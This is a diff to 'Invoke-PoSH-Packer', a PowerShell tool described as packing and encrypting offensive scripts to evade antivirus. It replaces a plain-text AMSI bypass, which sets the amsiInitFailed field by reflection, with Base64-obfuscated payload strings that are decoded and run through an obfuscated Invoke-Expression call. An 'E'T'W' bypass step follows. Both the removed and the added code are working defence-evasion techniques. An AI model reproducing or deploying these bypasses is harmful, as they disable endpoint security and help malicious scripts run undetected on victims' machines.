@@ -1,6 +1,6 @@
 # ==================================================================================================================
 # 'Invoke-PoSH-Packer' allows to pack and encrypt offensive PowerShell scripts in order to bypass AV solutions
-# Author: https://github.com/Jean-Francois-C / GNU General Public License v3.0
+# Author: https://github.com/JFR-C / GNU General Public License v3.0
 # ==================================================================================================================
 # Features:
 # - AES encryption and GZip/Deflate compression (based on 'Xencrypt')
@@ -20,7 +20,7 @@ Write-Output "
  | _ \___/ __| || |___| _ \___  __| |_____ _ _ 
  |  _/ _ \__ \ __ |___|  _/ _ |/ _| / / -_) '_|
  |_| \___/___/_||_|   |_| \__,|\__|_\_\___|_|  
-                                             v1.5
+                                             v1.6
 Usage: 
 > Invoke-PoSH-Packer -FileUrl https://URL/script.ps1 -OutFile C:\path\Packed-script.ps1
 > Invoke-PoSH-Packer -FilePath C:\path\script.ps1 -OutFile C:\path\Packed-script.ps1
@@ -145,14 +145,14 @@ function Invoke-PoSH-Packer {
         $stub_template += $code_fixed_order3 -join ''
         }
         
-        Write-Output "[*] Adding 'A'M'S'I' bypass"
-        $code_fixed_order4 += '${19} = "System.Management.Automation.A";${21} = "Utils";${20} = "si"' + "`r`n"
+        Write-Output "[*] Adding 'A'M'S'I' bypass" 
+        $code_fixed_order4 += '${19} = "QgBBAEwAKAAoADkAMAA3ADYAKgAyADIAOQA2AC8AMgAyADkANgApACkAOwBbAHMAeQBTAFQARQBtAC4AcgB1AE4AVABpAE0ARQAuAEkAbgBUAEUAcgBvAFAAUwBFAHIAdgBpAEMAZQBTAC4ATQBBAHIAUwBIAEEATABdADoAOgBjAG8AcAB5ACgAWwBiAFkAVABFAFsAXQBdADoAOgBOAEUAdwAoACgAOQAwADcANgApACkALAAwACwAJABzAHgASQBmADYAWQAyAFgAZQBfACwAKAA5ADAANwA2ACoANwA4ADEANAAvADcAOAAxADQAKQApADsAWwBTAHkAcwBUAGUAbQAuAHQASABSAEUAYQBEAGkAbgBnAC4AVABIAFIARQBBAGQAXQA6ADoAUwBsAGUARQBQACgANAAzADIAKQA7ACQAUQBNAFoATABGAFgAMgBGAFYAbQAuAGcAZQBUAGYAaQBFAGwARAAoACQAKAAoAFsAUwB5AFMAVABlAG0ALgBUAGUAWABUAC4AZQBuAEMAbwBkAEkAbgBHAF0AOgA6AGEAUwBDAGkASQAuAEcAZQBUAHMAVABSAEkATgBHACgAWwBCAHkAVABlAFsAXQBdACgAKAAxADcAKwA4ADAAKQAsACgAMwArADEAMAA2ACkALAAoACgAMQAxADUAKgA1ADQALwA1ADQAKQApACwAKAAxADAANQArADkANgAtADkANgApACwAKAA3ADIAKwAxADEAKQAsACgAMQAwADEAKwAxADUALQAxADUAKQAsACgAOAAzACsAMwAyACkALAAoADMANgArADcAOQApACwAKAA0ADcAKwA1ADgAKQAsACgAKAAwAHgAMwA1ADMANQAgAC0AYgB4AG8AUgAgADAAeAAzADUANQBhACkAKQAsACgAMQAxADAAKwAxADYALQAxADYAKQApACkAKQApACwAJABSAF8AdwBzAHEAaABRAFUAeQBMAHkAKQAuAHMAZQB0AHYAYQBMAHUAZQAoACQATgB1AGwAbAAsACQATgBVAEwATAApADsAJABRAE0AegBMAGYAWAAyAGYAdgBtAC4ARwBFAFQAZgBJAEUATABkACgAJAAoACgAJwB0AHgAZQB0AG4AbwBDAGkAcwBtAGEAJwBbACgAMQAwACsAOAAtADgAKQAuAC4AMABdACAALQBKAE8ASQBuACAAJwAnACkAKQAsACQAcgBfAFcAUwBxAEgAUQB1AHkATAB5ACkALgBzAGUAVABWAGEAbABVAEUAKAAkAG4AdQBMAEwALABbAGkAbgB0AFAAdAByAF0AJABTAFgASQBmADYAWQAyAHgAZQBfACkAfQA="' + "`r`n"
         $stub_template += $code_fixed_order4 -join ''
-        $code_fixed_order5 += '${22} = [Ref].Assembly.GetType((${19}+"m"+${20}+${21}));${24}="Failed"' + "`r`n"
+        $code_fixed_order5 += '${20} = "IwAgAFMAdAB1AGIAOgAgAEYAbwByAGMAZQBFAHIAcgBvAHIACgAmACAAewAkAGUAaQBfADMAWABOAGEASwBVAGMAaQBxAD0AWwBBAFAAcABkAE8AbQBhAGkAbgBdADoAOgBjAHUAcgByAGUATgB0AGQATwBNAEEAaQBuAC4AZwBlAFQAQQBTAFMAZQBtAEIAbABJAEUAUwAoACkAfABXAGgAZQByAGUALQBPAGIAagBFAGMAdAB7ACQAXwAuAEwAbwBDAEEAdABpAE8AbgAgAC0AQQBuAEQAIAAkAF8ALgBsAG8AYwBhAFQASQBPAE4ALgBlAE4ARABzAHcASQB0AGgAKAAnAFMAeQBzAHQAZQBtAC4ATQBhAG4AYQBnAGUAbQBlAG4AdAAuAEEAdQB0AG8AbQBhAHQAaQBvAG4ALgBkAGwAbAAnACkAfQA7AFsAcwBZAHMAVABlAE0ALgBUAEgAUgBlAGEARABJAE4ARwAuAFQASAByAEUAQQBkAF0AOgA6AFMAbABlAEUAUAAoADgAOQApADsAJABSAF8AdwBTAHEASABRAFUAWQBsAFkAPQBbAHMAWQBzAHQAZQBNAC4AcgBFAEYATABFAGMAVABpAE8AbgAuAGIASQBOAGQAaQBOAGcAZgBMAEEARwBTAF0AJwBOAG8AbgBQAHUAYgBsAGkAYwAsAFMAdABhAHQAaQBjACcAOwAkAEEAcgB1ADYAMgBwAD0AJwBtADkAMQBUAEcAYgBSAGgAawA3AG0AcwAnADsAJABxAE0AegBMAGYAWAAyAEYAVgBtAD0AJABlAGkAXwAzAHgATgBhAGsAdQBjAGkAUQAuAEcAZQB0AFQAeQBQAEUAcwAoACkAfABXAGgARQBSAGUALQBvAEIASgBlAGMAdAB7ACQAXwAuAE4AQQBNAEUAIAAtAGUAUQAgACQAKAAoACcAcwBsAGkAdABVAGkAcwBtAEEAJwBbACgAMABYADYANgAwAEUAIAAtAEIAeABvAFIAIAAwAFgANgA2ADAANgApAC4ALgAwAF0AIAAtAEoATwBJAE4AIAAnACcAKQApAH0AOwAkAGUAMgB1AGoAOQBBAGQAZAAzAGUANQBoADMAPQAnAFAAOABLAFUAaABEAG0ATQA0AGEASgBOAHcAMgBFAG8AeAAnADsAJABTAFgAaQBmADYAeQAyAHgARQBfAD0AWwBTAFkAcwB0AEUAbQAuAHIAdQBOAHQASQBtAGUALgBJAG4AdABFAHIATwBQAFMAZQBSAFYAaQBDAEUAUwAuAG0AYQBSAHMAaABhAEwAXQA6ADoAYQBsAGwATwBjAEgAZwBMAG8A"' + "`r`n"
         $stub_template += $code_fixed_order5 -join ''
-        $code_fixed_order6 += '${23} = ${22}.GetField(("am"+${20}+"Init"+${24}),"NonPublic,Static")' + "`r`n"
+        $code_fixed_order6 += '${21} = ([SySTem.TEXT.enCoDing]::UNICoDE.GETstring([SYStEm.ConveRt]::FrOmbaSe64sTRING(${20}+${19})))' + "`r`n"
         $stub_template += $code_fixed_order6 -join ''
-        $code_fixed_order7 += '${23}.SetValue($0x00,$true)' + "`r`n"
+        $code_fixed_order7 += "iN'v'Oke-exPReS'S'iOn"+'(${21})' + "`r`n"
         $stub_template += $code_fixed_order7 -join ''
         
         Write-Output "[*] Adding 'E'T'W' bypass" 
